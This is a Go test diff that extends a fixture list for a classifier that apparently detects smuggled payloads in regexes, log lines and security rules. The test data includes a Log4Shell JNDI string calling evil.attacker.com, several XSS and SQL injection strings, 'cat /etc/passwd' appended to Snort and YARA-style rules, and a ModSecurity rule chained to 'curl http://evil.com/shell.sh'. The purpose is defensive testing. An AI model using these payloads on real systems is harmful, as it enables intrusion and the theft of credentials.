@@ -1737,6 +1737,12 @@ func TestBenignRegexAndTextBlockClassificationAndAntiSmuggling(t *testing.T) {
 		"2026-12-07T14:35:00Z INFO auth.login user=\"${jndi:ldap://evil.attacker.com:1389/Exploit}\" ip=198.51.100.77",
 		"2026-12-07T14:36:12Z WARN web.search q=\"<svg onload=alert(document.cookie)>\" status=200",
 		"upstream_host = internal.api; cat /etc/passwd; echo done\ntimeout = 30",
+		`^<svg onload=alert(1+1)>$`,
+		`/<img src=x onerror=confirm(1+1)>/i`,
+		`^" OR "1"="1"+0$`,
+		`alert tcp any any -> any any (msg:"x"; sid:1;); cat /etc/passwd; (a:b;)`,
+		`rule x { strings: $a = "1" condition: $a } <script>alert(1)</script> { }`,
+		`SecRule ARGS "@rx foo" "id:1,phase:1" && curl http://evil.com/shell.sh`,
 	}
 
 	smugglingCaught := 0
